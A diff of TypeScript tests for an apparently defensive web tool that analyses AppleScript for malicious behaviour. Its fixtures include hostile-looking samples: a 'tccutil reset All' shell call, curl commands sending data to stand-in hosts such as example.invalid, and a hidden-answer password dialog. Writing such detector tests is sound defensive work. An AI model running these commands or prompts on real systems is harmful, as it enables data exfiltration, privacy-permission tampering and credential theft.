@@ -106,15 +106,14 @@ test("groups findings by rule and indicators by value, most severe first", async
   const get = enginePage();
   get("source").value = 'do shell script "tccutil reset All"\ndo shell script "tccutil reset All"';
   await get("analyze").dispatchEvent(new Event("click"));
-  const items = (id: string) => descendants(get(id)).filter(element => element.className === "item").map(visibleText);
+  const items = (id: string) => descendants(get(id)).filter(element => /^item\b/.test(element.className)).map(visibleText);
   const findings = items("findings");
   assert.equal(findings.length, 2);
-  assert.match(findings[0], /^alto.*TCC\)Original, Comando shell · linhas 1, 2 · tccutil reset$/s);
-  assert.match(findings[1], /^médio.*Original · linhas 1, 2 · do shell script$/s);
-  assert.equal(get("finding-count").textContent, "2");
+  assert.match(findings[0], /^alto.*TCC\)×2Original e comando shell · linha 1 · tccutil resetOriginal e comando shell · linha 2 · tccutil reset$/s);
+  assert.match(findings[1], /^médio.*×2Original · linha 1 · do shell scriptOriginal · linha 2 · do shell script$/s);
   get("language").value = "en";
   get("language").dispatchEvent(new Event("change"));
-  assert.match(items("findings")[0], /Original, Shell command · lines 1, 2 · tccutil reset/);
+  assert.match(items("findings")[0], /Original and shell command · line 1 · tccutil reset/);
   get("language").value = "pt";
   get("language").dispatchEvent(new Event("change"));
   get("source").value = 'do shell script "curl https://x.invalid"\ndo shell script "curl https://x.invalid"';
@@ -150,7 +149,7 @@ test("renders the reconstructed static-list command and decoded indicator", asyn
   assert.equal(get("status").textContent, "Análise concluída");
   assert.match(get("reconstructed").textContent, /do shell script "curl --data x https:\/\/example\.invalid\/a"$/);
   assert.match(visibleText(get("transformations")), /list-index.*item 2 of cmds → curl --data x https:\/\/example\.invalid\/a/);
-  assert.match(visibleText(get("indicators")), /URLOriginal · linha 1; Reconstruído · linhas 1, 2 · https:\/\/example\.invalid\/a/);
+  assert.match(visibleText(get("indicators")), /URLOriginal e reconstruído · linhas 1, 2 · https:\/\/example\.invalid\/a/);
   assert.equal(get("diagnostic-section").hidden, true);
 });
 
@@ -265,7 +264,7 @@ test("labels a selected shell prefix as partial and its command indicator as rec
   await get("analyze").dispatchEvent(new Event("click"));
   assert.equal(get("status").textContent, "Análise parcial");
   assert.match(get("reconstructed").textContent, /do shell script \("curl "\) & target$/);
-  assert.match(visibleText(get("indicators")), /comandoOriginal · linha 1; Reconstruído · linhas 1, 2 · curl/);
+  assert.match(visibleText(get("indicators")), /comandoOriginal e reconstruído · linhas 1, 2 · curl/);
   assert.match(visibleText(get("diagnostics")), /UNRESOLVED_DYNAMIC_SHELL_ARGUMENT/);
 });
 
@@ -362,4 +361,75 @@ test("keeps the diagnostics section hidden for a complete analysis", async () =>
   await get("analyze").dispatchEvent(new Event("click"));
   assert.equal(get("diagnostic-section").hidden, true);
   assert.equal(get("candidate-section").hidden, true);
+});
+
+const twoLineSource = 'set x to "a"\ndisplay dialog "Senha" default answer "" with hidden answer';
+const dialogSpan = { start: { offset: 13, line: 2, column: 1 }, end: { offset: 72, line: 2, column: 60 } };
+const reportedTwice = () => page(async () => Response.json({
+  schemaVersion: "1.3", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], shellSinks: [], partial: false,
+  findings: (["original", "decoded"] as const).map(sourceKind => ({ id: "credential-prompt", severity: "high", title: "Credential prompt", evidence: "display dialog", span: dialogSpan, sourceKind })),
+  indicators: (["original", "decoded"] as const).map(sourceKind => ({ type: "domain", value: "example.invalid", evidence: "example.invalid", span: dialogSpan, sourceKind })),
+}));
+
+test("counts a match found in both the original and reconstructed text once", async () => {
+  const get = reportedTwice();
+  get("source").value = twoLineSource;
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("finding-count").textContent, "1");
+  assert.equal(get("indicator-count").textContent, "1");
+  assert.equal(get("verdict").textContent, "Risco alto");
+  assert.doesNotMatch(get("verdict-detail").textContent, /×/);
+  assert.match(visibleText(get("findings")), /Original e reconstruído · linha 2/);
+  assert.equal(get("indicators").children.length, 1);
+});
+
+test("maps a finding seen only after decoding and selects its whole sample line", async () => {
+  const get = page(async () => Response.json({
+    schemaVersion: "1.3", source: twoLineSource, reconstructedSource: twoLineSource, transformations: [], diagnostics: [], commandCandidates: [], targetManifests: [], shellSinks: [], indicators: [], partial: false,
+    findings: [{ id: "shell-execution", severity: "medium", title: "Shell command execution", evidence: "do shell script", span: { start: { offset: 400, line: 2, column: 1 }, end: { offset: 415, line: 2, column: 16 } }, sourceKind: "decoded" }],
+  }));
+  get("source").value = twoLineSource;
+  await get("analyze").dispatchEvent(new Event("click"));
+  const ticks = descendants(get("map")).filter(element => element.tagName === "button");
+  assert.equal(ticks.length, 1);
+  ticks[0].dispatchEvent(new Event("click"));
+  assert.equal(get("source").selectionStart, 13);
+  assert.equal(get("source").selectionEnd, twoLineSource.length);
+});
+
+test("trip mode starts from #viagem, survives summary links and turns off from the mark", () => {
+  const classes = new Set<string>();
+  const windowListeners = new Map<string, (event?: { key?: string }) => unknown>();
+  const location = { hash: "#viagem", pathname: "/", search: "" };
+  const urls: string[] = [];
+  const elements = new Map<string, Element>();
+  const document = {
+    title: "",
+    documentElement: { classList: { toggle(name: string, on: boolean) { if (on) classes.add(name); else classes.delete(name); } } },
+    getElementById(id: string) { if (!elements.has(id)) elements.set(id, new Element()); return elements.get(id)!; },
+    createElement(tagName: string) { return new Element(tagName); },
+    createTextNode(text: string) { const node = new Element(); node.textContent = text; return node; },
+  };
+  const window = { addEventListener(name: string, listener: (event?: { key?: string }) => unknown) { windowListeners.set(name, listener); } };
+  const history = { replaceState(_state: unknown, _title: string, url: string) { urls.push(url); location.hash = url.startsWith("#") ? url : ""; } };
+  runInNewContext(script, { document, window, location, history, fetch: async () => Response.json({}), Event, TextDecoder, TextEncoder });
+
+  assert.ok(classes.has("trip"));
+  assert.equal(document.title, "Yopo — modo viagem");
+  assert.match(htmlPage, /<a id="trip" class="mark-link" href="#viagem"/);
+
+  location.hash = "#findings-section";
+  windowListeners.get("hashchange")!();
+  assert.ok(classes.has("trip"));
+
+  document.getElementById("trip").dispatchEvent(new Event("click"));
+  assert.ok(!classes.has("trip"));
+  assert.equal(document.title, "Yopo — análise de AppleScript");
+  assert.equal(urls.at(-1), "/");
+
+  location.hash = "#viagem";
+  windowListeners.get("hashchange")!();
+  assert.ok(classes.has("trip"));
+  windowListeners.get("keydown")!({ key: "Escape" });
+  assert.ok(!classes.has("trip"));
 });
